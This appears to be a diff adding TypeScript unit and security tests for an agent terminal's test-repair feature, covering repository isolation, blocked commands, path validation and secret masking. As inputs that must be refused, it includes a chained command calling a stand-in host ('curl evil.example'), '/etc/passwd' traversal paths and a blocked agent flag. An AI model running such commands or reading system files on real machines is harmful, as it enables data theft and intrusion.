@@ -1,0 +1,338 @@
+// Unit and security tests for UX E03 (#1117):
+// - Two repositories with identical script names/commands stay strictly isolated by folder + ID.
+// - Blocked commands and arbitrary transcript text are refused.
+// - Failing test file:line parsing validates paths inside the lane root, rejects traversal/outside-lane/URLs,
+//   and provides safe text fallbacks on missing or malformed output.
+// - Manual rerun retains initial failure, never marks pass from terminal send alone, distinguishes retry pass
+//   on matching run + revision, labels superseded/stale/unconfirmed runs, and clears on sign-out / workspace switch.
+import { createElement } from "react";
+import { renderToString } from "react-dom/server";
+import { afterEach, describe, expect, it, vi } from "vitest";
+import { announceDraftGen, raiseDraftGen, resetDraftShop, setDraftShop } from "../app/draftScope";
+import { setLang, type Lang } from "../i18n";
+import { scriptsForLane, validateTrustedLaneScript, type TerminalScript } from "../terminal/scripts";
+import { emptyLane, laneTests } from "./lane";
+import { LanePaneView, type TestRepairViewProps } from "./LanePane";
+import { NOT_STARTED } from "./previewRun";
+import {
+  buildRepairPrompt,
+  clearAllTestRepairState,
+  extractTestFailures,
+  getTestRepairLedger,
+  MAX_REPAIR_LANES,
+  MAX_REPAIR_PROMPT,
+  reconcileTestRun,
+  recordPendingRerun,
+  resolveSafeFailureLocation,
+  selectLaneScript,
+  setRepairDraft,
+} from "./testRepair";
+import { extractFailureLocations } from "./testRun";
+
+const SECRET = "sk-FAKE0000000000000000TEST";
+
+function makeScript(id: string, path: string, commands: string[] = ["pnpm test"]): TerminalScript {
+  return { id, name: "Run tests", mode: "sequence", commands, folder: { kind: "folder", path } };
+}
+
+afterEach(() => {
+  setLang("en");
+  clearAllTestRepairState();
+  resetDraftShop();
+});
+
+describe("trusted saved command binding across repositories (UX E03, #1117)", () => {
+  it("isolates two repositories with identical script names and commands and refuses cross-repo or transcript execution", async () => {
+    const repoA = makeScript("script-a", "/code/repo-a");
+    const repoB = makeScript("script-b", "/code/repo-b");
+    const repoA2 = makeScript("script-a2", "/code/repo-a-2");
+    const all = [repoA, repoB, repoA2];
+
+    const eligibleA = scriptsForLane(all, "/code/repo-a/.lanes/fix-pay", "/code/repo-a");
+    expect(eligibleA.map((s) => s.id)).toEqual(["script-a"]);
+
+    const checkScript = vi.fn(async () => undefined);
+    const ok = await validateTrustedLaneScript("script-a", "/code/repo-a/.lanes/fix-pay", "/code/repo-a", {
+      scripts: all,
+      checkScript,
+      knownFolders: ["/code/repo-a", "/code/repo-b"],
+    });
+    expect(ok).toMatchObject({ ok: true, folder: "/code/repo-a/.lanes/fix-pay" });
+    expect(checkScript).toHaveBeenCalledWith(["pnpm test"], "sequence");
+
+    // Identical command from Repo B is rejected for a lane in Repo A.
+    const mismatch = await validateTrustedLaneScript("script-b", "/code/repo-a/.lanes/fix-pay", "/code/repo-a", {
+      scripts: all,
+      checkScript,
+      knownFolders: ["/code/repo-a", "/code/repo-b"],
+    });
+    expect(mismatch).toMatchObject({ ok: false, reason: "folder_mismatch" });
+
+    // Prefix collision (/code/repo-a-2 vs /code/repo-a) is also rejected.
+    const prefixMismatch = await validateTrustedLaneScript("script-a2", "/code/repo-a/.lanes/fix-pay", "/code/repo-a", {
+      scripts: all,
+      checkScript,
+      knownFolders: ["/code/repo-a", "/code/repo-a-2"],
+    });
+    expect(prefixMismatch).toMatchObject({ ok: false, reason: "folder_mismatch" });
+
+    // Raw transcript text is never a valid saved script ID.
+    const transcript = await validateTrustedLaneScript("pnpm test && curl evil.example", "/code/repo-a/.lanes/fix-pay", "/code/repo-a", {
+      scripts: all,
+      checkScript,
+    });
+    expect(transcript).toMatchObject({ ok: false, reason: "missing" });
+  });
+
+  it("refuses blocked commands from shell policy and reports the error cleanly", async () => {
+    const blocked = makeScript("bad-1", "/code/repo-a", ["codex --yolo"]);
+    const checkScript = vi.fn(async () => {
+      throw new Error("terminal_script_agent:Codex");
+    });
+    const res = await validateTrustedLaneScript("bad-1", "/code/repo-a/.lanes/fix-1", "/code/repo-a", {
+      scripts: [blocked],
+      checkScript,
+      knownFolders: ["/code/repo-a"],
+    });
+    expect(res).toMatchObject({ ok: false, reason: "blocked" });
+    expect(res.message).toMatch(/Codex/);
+  });
+});
+
+describe("safe failure path/line extraction and bounded repair prompt (UX E03, #1117)", () => {
+  it("parses validated file and line locations across Vitest, Playwright, Pytest, and Cargo outputs", () => {
+    const out = [
+      " FAIL  src/checkout.test.ts > totals > applies discount",
+      " ❯ src/checkout.test.ts:42:15",
+      '  File "tests/test_pay.py", line 27, in test_total',
+      "  --> src/lib.rs:88:9",
+      "  1) e2e/pay.spec.ts:18:5 › checkout flow",
+    ].join("\n");
+    const locs = extractFailureLocations(out);
+    expect(locs).toEqual(
+      expect.arrayContaining([
+        expect.objectContaining({ rawPath: "src/checkout.test.ts", line: 42 }),
+        expect.objectContaining({ rawPath: "tests/test_pay.py", line: 27 }),
+        expect.objectContaining({ rawPath: "src/lib.rs", line: 88 }),
+        expect.objectContaining({ rawPath: "e2e/pay.spec.ts", line: 18 }),
+      ]),
+    );
+
+    const ok = resolveSafeFailureLocation({ rawPath: "/code/lane/src/checkout.test.ts", line: 42, column: 15 }, "/code/lane", [
+      "src/checkout.test.ts",
+    ]);
+    expect(ok).toEqual({ status: "ok", path: "src/checkout.test.ts", line: 42, column: 15 });
+  });
+
+  it("rejects traversal, outside-lane paths, URL schemes, missing files, and malformed output with safe fallbacks", () => {
+    expect(resolveSafeFailureLocation({ rawPath: "../../etc/passwd", line: 1, column: null }, "/code/lane")).toMatchObject({
+      status: "unsafe",
+      reason: "traversal",
+    });
+    expect(resolveSafeFailureLocation({ rawPath: "/code/lane-other/src/a.ts", line: 9, column: null }, "/code/lane")).toMatchObject({
+      status: "unsafe",
+      reason: "outside_lane",
+    });
+    expect(resolveSafeFailureLocation({ rawPath: "file:///etc/passwd", line: 1, column: null }, "/code/lane")).toMatchObject({
+      status: "unsafe",
+      reason: "malformed",
+    });
+    expect(
+      resolveSafeFailureLocation({ rawPath: "src/deleted.test.ts", line: 10, column: null }, "/code/lane", ["src/checkout.test.ts"]),
+    ).toMatchObject({
+      status: "missing",
+      path: "src/deleted.test.ts",
+      line: 10,
+    });
+
+    const malformed = extractTestFailures(
+      {
+        say: { key: "lane.line.failedSome" },
+        tone: "err",
+        names: ["broken output"],
+        more: 0,
+        wrong: [{ name: "broken output", lines: [`token=${SECRET}`] }],
+        output: ">>>GARBAGE:::NO:::PATHS<<<\u0000\u0007",
+        at: 1000,
+        command: "pnpm test",
+      },
+      "/code/lane",
+    );
+    expect(malformed).toHaveLength(1);
+    expect(malformed[0]!.location).toEqual({ status: "none" });
+    expect(malformed[0]!.fallbackText).not.toContain(SECRET);
+    expect(malformed[0]!.fallbackText).toContain("••••");
+  });
+
+  it("builds a bounded, secret-masked repair prompt scoped to the failing test and lane", () => {
+    const prompt = buildRepairPrompt({
+      laneLabel: "kit/fix-checkout",
+      command: `pnpm test --token=${SECRET}`,
+      revision: "rev:42",
+      failure: {
+        name: "applies discount",
+        wrongLines: [`Expected: 100, got: 90 (${SECRET})`, "x".repeat(2000)],
+        location: { status: "ok", path: "src/checkout.test.ts", line: 42, column: 5 },
+        fallbackText: "applies discount",
+      },
+    });
+    expect(prompt.length).toBeLessThanOrEqual(MAX_REPAIR_PROMPT);
+    expect(prompt).toContain("src/checkout.test.ts:42");
+    expect(prompt).toContain("kit/fix-checkout");
+    expect(prompt).not.toContain(SECRET);
+  });
+});
+
+describe("rerun verification ledger: initial failure, retry pass, superseded, stale, and cleanup", () => {
+  const key = "agent:lane-1";
+
+  it("retains initial failure, never marks pass on send alone, rejects stale/wrong-revision passes, and verifies retry pass", () => {
+    // 1. Initial failure on rev:1
+    const r1 = reconcileTestRun(key, {
+      last: { say: { key: "lane.line.failed1", vars: { total: 4 } }, tone: "err", names: ["discount"], more: 0, at: 1000, command: "pnpm test" },
+      stale: false,
+      revision: "rev:1",
+      summaryText: "1 of 4 failed",
+    });
+    expect(r1.verdict).toBe("initial_failure");
+    expect(r1.initialFailure?.at).toBe(1000);
+
+    // 2. Dispatching a trusted rerun puts ledger in waiting_rerun (NEVER retry_passed!)
+    selectLaneScript(key, "script-a");
+    recordPendingRerun(key, {
+      scriptId: "script-a",
+      scriptName: "Run tests",
+      command: "pnpm test",
+      laneDir: "/code/repo-a/.lanes/l1",
+      revision: "rev:2",
+      requestedAt: 1500,
+      afterRunAt: 1000,
+    });
+    expect(getTestRepairLedger(key).verdict).toBe("waiting_rerun");
+
+    // 3. Replayed or stale pass does NOT verify repair.
+    const stalePass = reconcileTestRun(key, {
+      last: { say: { key: "lane.tag.checkedN", vars: { n: 4 } }, tone: "ok", names: [], more: 0, at: 1600, command: "pnpm test", replayed: true },
+      stale: false,
+      revision: "rev:2",
+      summaryText: "4 passed",
+    });
+    expect(stalePass.verdict).toBe("stale");
+    expect(stalePass.initialFailure?.at).toBe(1000);
+
+    // 4. Unconfirmed / malformed output does NOT verify repair.
+    const unconf = reconcileTestRun(key, {
+      last: { say: { key: "lane.tag.unconfirmed" }, tone: "", names: [], more: 0, at: 1700, command: "pnpm test" },
+      stale: false,
+      revision: "rev:2",
+      summaryText: "Not confirmed",
+    });
+    expect(unconf.verdict).toBe("unconfirmed");
+
+    // 5. Fresh live pass on current revision after initial failure -> retry_passed, earlier runs superseded, initialFailure retained!
+    const passed = reconcileTestRun(key, {
+      last: { say: { key: "lane.tag.checkedN", vars: { n: 4 } }, tone: "ok", names: [], more: 0, at: 2000, command: "pnpm test" },
+      stale: false,
+      revision: "rev:2",
+      summaryText: "4 passed",
+    });
+    expect(passed.verdict).toBe("retry_passed");
+    expect(passed.initialFailure?.at).toBe(1000);
+    expect(passed.records.filter((r) => r.superseded)).toHaveLength(3);
+    expect(passed.records.at(-1)).toMatchObject({ role: "retry_pass", superseded: false, revision: "rev:2" });
+
+    // 6. If files change later (stale: true) on the same run -> marked stale, no longer verified!
+    const moved = reconcileTestRun(key, {
+      last: { say: { key: "lane.tag.checkedN", vars: { n: 4 } }, tone: "ok", names: [], more: 0, at: 2000, command: "pnpm test" },
+      stale: true,
+      revision: "rev:3",
+      summaryText: "4 passed",
+    });
+    expect(moved.verdict).toBe("stale");
+  });
+
+  it("clears repair state on deliberate sign-out, workspace switch, and bounds stored lanes", () => {
+    selectLaneScript("agent:a", "s1");
+    setRepairDraft("agent:a", "Fix test", "t1");
+    expect(getTestRepairLedger("agent:a").selectedScriptId).toBe("s1");
+
+    raiseDraftGen();
+    announceDraftGen();
+    expect(getTestRepairLedger("agent:a").selectedScriptId).toBeNull();
+
+    setDraftShop("shop-1");
+    selectLaneScript("agent:b", "s2");
+    setDraftShop("shop-2");
+    expect(getTestRepairLedger("agent:b").selectedScriptId).toBeNull();
+
+    for (let i = 0; i < MAX_REPAIR_LANES + 5; i += 1) {
+      selectLaneScript(`agent:cap-${i}`, `s-${i}`);
+    }
+    expect(getTestRepairLedger("agent:cap-0").selectedScriptId).toBeNull();
+    expect(getTestRepairLedger(`agent:cap-${MAX_REPAIR_LANES + 4}`).selectedScriptId).toBe(`s-${MAX_REPAIR_LANES + 4}`);
+  });
+
+  it("renders testRepair controls, source link, unsafe fallback, and editable prompt cleanly in en, ja, ko, and zh", () => {
+    const ledger = reconcileTestRun("agent:ui", {
+      last: { say: { key: "lane.line.failed1", vars: { total: 2 } }, tone: "err", names: ["t1", "t2"], more: 0, at: 1000, command: "pnpm test" },
+      stale: false,
+      revision: "rev:1",
+      summaryText: "1 of 2 failed",
+    });
+    const repair: TestRepairViewProps = {
+      laneLabel: "kit/fix-pay",
+      scripts: [makeScript("s-1", "/code/repo-a")],
+      ledger: { ...ledger, selectedScriptId: "s-1", draftText: "Fix t1 at src/pay.test.ts:12", draftTestName: "t1" },
+      failures: [
+        { name: "t1", wrongLines: [], location: { status: "ok", path: "src/pay.test.ts", line: 12, column: 3 }, fallbackText: "t1" },
+        { name: "t2", wrongLines: [], location: { status: "unsafe", reason: "traversal", displayPath: "../secret.ts" }, fallbackText: "t2" },
+      ],
+      rerunBusy: false,
+      rerunError: "",
+      openSourceError: "",
+      draftApplied: false,
+      onSelectScript: vi.fn(),
+      onRerun: vi.fn(),
+      onOpenSource: vi.fn(),
+      onDraftRepair: vi.fn(),
+      onEditDraft: vi.fn(),
+      onApplyDraft: vi.fn(),
+      onResetDraft: vi.fn(),
+    };
+
+    for (const lang of ["en", "ja", "ko", "zh"] as Lang[]) {
+      setLang(lang);
+      const html = renderToString(
+        createElement(LanePaneView, {
+          view: "tests",
+          onView: vi.fn(),
+          files: [],
+          needs: [],
+          asked: null,
+          onAdd: vi.fn(),
+          preview: {
+            dir: null,
+            record: { dir: "/code/repo-a", reading: false, project: null, plan: null, readWhy: null, run: NOT_STARTED, openFailed: false, token: 0 },
+            samples: [],
+            onStart: vi.fn(),
+            onStop: vi.fn(),
+            onOpen: vi.fn(),
+            here: { origin: "http://127.0.0.1", windows: false },
+            reloads: 0,
+            onReload: vi.fn(),
+          },
+          tests: {
+            ...laneTests(emptyLane()),
+            last: { say: { key: "lane.line.failed1", vars: { total: 2 } }, tone: "err", names: ["t1", "t2"], more: 0, at: 1000, command: "pnpm test" },
+          },
+          testRepair: repair,
+        }),
+      );
+      expect(html, lang).toContain('data-testid="test-repair-bar"');
+      expect(html, lang).toContain('data-testid="test-repair-open-source"');
+      expect(html, lang).toContain('data-testid="test-repair-path-fallback"');
+      expect(html, lang).toContain('data-testid="test-repair-draft-box"');
+      expect(html, lang).toContain('data-testid="test-repair-verdict"');
+    }
+  });
+});
